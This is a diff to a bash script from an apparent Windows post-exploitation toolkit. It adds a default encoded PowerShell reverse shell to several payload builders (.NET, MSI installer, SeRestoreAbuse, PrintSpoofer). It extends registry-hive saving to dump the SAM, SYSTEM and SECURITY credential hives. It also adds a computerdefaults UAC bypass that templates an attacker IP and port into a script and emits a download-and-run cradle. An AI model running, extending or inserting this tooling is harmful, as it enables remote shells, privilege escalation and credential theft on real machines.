@@ -229,13 +229,18 @@ create_dotnet_web() {
 
 }
 
+get_default_windows_reverse_shell() {
+    set_powershell_interactive_shell_memory
+    cmd=$(encode_powershell "$cmd")
+}
+
 create_dotnet() {
     local project_name="dotnet_project"
     if [[ ! -d "$project_name" ]]; then
         mkdir "$project_name"
     fi
     if [[ -z "$cmd" ]]; then
-        cmd=$(get_powershell_reverse_shell)
+        get_default_windows_reverse_shell
     fi
     cp -rf $SCRIPTDIR/../cs/exe_project/* "$project_name"
     cp -rf $SCRIPTDIR/../cs/CommandExecutor.cs "$dotnet_project_name"
@@ -259,7 +264,7 @@ create_se_restore_abuse() {
     cp "$SCRIPTDIR/../c/SeRestoreAbuse.cpp" .
     x86_64-w64-mingw32-gcc -o SeRestoreAbuse.exe SeRestoreAbuse.cpp -lstdc++ -static
     if [[ -z $cmd ]]; then
-        cmd=$(get_powershell_interactive_shell)
+        get_default_windows_reverse_shell    
     fi
     set_windows_temp_dir
     create_run_windows_exe
@@ -275,8 +280,9 @@ create_restart_windows() {
 }
 
 create_msi_installer() {
+    set_windows_temp_dir
     if [[ -z "$cmd" ]]; then
-        cmd=$(get_powershell_reverse_shell)
+        get_default_windows_reverse_shell
     fi
     local wix_directory="wix"
     if [[ ! -d "$wix_directory" ]]; then
@@ -482,7 +488,7 @@ perform_printspoofer() {
     set_windows_temp_dir
     generate_windows_download "printspoofer.exe" "$temp_dir\\printspoofer.exe"
     if [[ -z "$cmd" ]]; then
-        cmd=$(get_powershell_interactive_shell)
+        get_default_windows_reverse_shell
     fi
     if [[ -z "$run_in_background" ]]; then
         run_in_background="true"
@@ -506,7 +512,9 @@ perform_god_potato() {
     if [[ -z "$cmd" ]]; then
         create_windows_scheduled_task_powershell
         cmd="$output_cmd"
+        echo "output_cmd: $output_cmd"
         cmd=$(encode_powershell "$cmd")
+        echo "Encoded command: $cmd"
     fi
     local path
     if [[ ! -z "$temp_dir" ]]; then
@@ -788,10 +796,15 @@ perform_local_regsave() {
     if [ -z "$target_system" ]; then
         target_system=$target_ip.system.hive
     fi
+    if [[ -z $target_security ]]; then
+        target_security=$target_ip.security.hive
+    fi
     echo "reg save hklm\sam $temp_dir\\$target_sam"
     echo "reg save hklm\system $temp_dir\\$target_system"
+    echo "reg save hklm\security $temp_dir\\$target_security"
     upload_file "$target_sam" "$temp_dir\\$target_sam"
     upload_file "$target_system" "$temp_dir\\$target_system"
+    upload_file "$target_security" "$temp_dir\\$target_security"
 }
 
 perform_shadowcopy() {
@@ -809,8 +822,8 @@ perform_shadowcopy() {
     set_windows_temp_dir
     echo "cmd /c copy \\\\?\\GLOBALROOT\\Device\\$shadowcopy_name\\Windows\\System32\\config\\SAM $temp_dir\\$target_sam"
     echo "cmd /c copy \\\\?\\GLOBALROOT\\Device\\$shadowcopy_name\\Windows\\System32\\config\\SYSTEM $temp_dir\\$target_system"
-    upload_file "$target_sam" "$temp_dir\\$target_sam"
-    upload_file "$target_system" "$temp_dir\\$target_system"
+    upload_file "$target_sam" 
+    upload_file "$target_system" 
 }
 
 create_windows_scheduled_task() {
@@ -909,4 +922,28 @@ create_modify_service() {
     echo "sc.exe config $service_name obj= LocalSystem"
     echo "sc.exe start $service_name"
     echo "sc.exe sidtype $service_name none"
+}
+
+
+perform_uac_bypass_computerdefaults() {
+    if [[ -z $target_binary ]]; then
+        local target_architecture="x86"    
+        build_conpty_exe
+        target_binary=$target_build_dir/$output_file
+    fi
+    if [[ -z $target_location ]]; then
+        set_windows_temp_dir
+        target_location="$temp_dir\\$output_file"
+    fi
+    echo "target_binary: $target_binary"
+    echo "target_location: $target_location"    
+    local target_binary_escaped=$(escape_sed $target_binary)
+    local target_location_escaped=$(escape_sed $target_location)
+    local target_psfile="uac_bypass_computerdefaults_${output_file}.ps1"
+    cp $SCRIPTDIR/../ps1/uac_bypass_computerdefaults.ps1 $target_psfile
+    sed -i "s/{target_binary}/$target_binary_escaped/g" $target_psfile
+    sed -i "s/{target_location}/$target_location_escaped/g" $target_psfile
+    sed -i "s/{http_ip}/$http_ip/g" $target_psfile
+    sed -i "s/{http_port}/$http_port/g" $target_psfile
+    generate_iwr_cradle "$target_psfile"
 }
